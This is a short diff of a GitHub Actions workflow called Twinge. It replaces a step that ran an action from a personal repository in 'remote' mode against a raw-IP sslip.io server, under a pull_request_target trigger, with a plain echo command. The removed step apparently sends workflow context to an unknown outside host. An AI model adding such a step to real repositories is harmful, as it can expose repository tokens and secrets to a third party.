@@ -1,7 +1,6 @@
 name: Twinge
 
-on:
-  pull_request_target:
+on: pull_request_target
 
 permissions:
   contents: read
@@ -11,7 +10,4 @@ jobs:
   twinge:
     runs-on: ubuntu-latest
     steps:
-      - uses: RaYYeR220/twinge@main
-        with:
-          mode: remote
-          server: https://23.251.137.141.sslip.io
+      - run: echo twinge alive
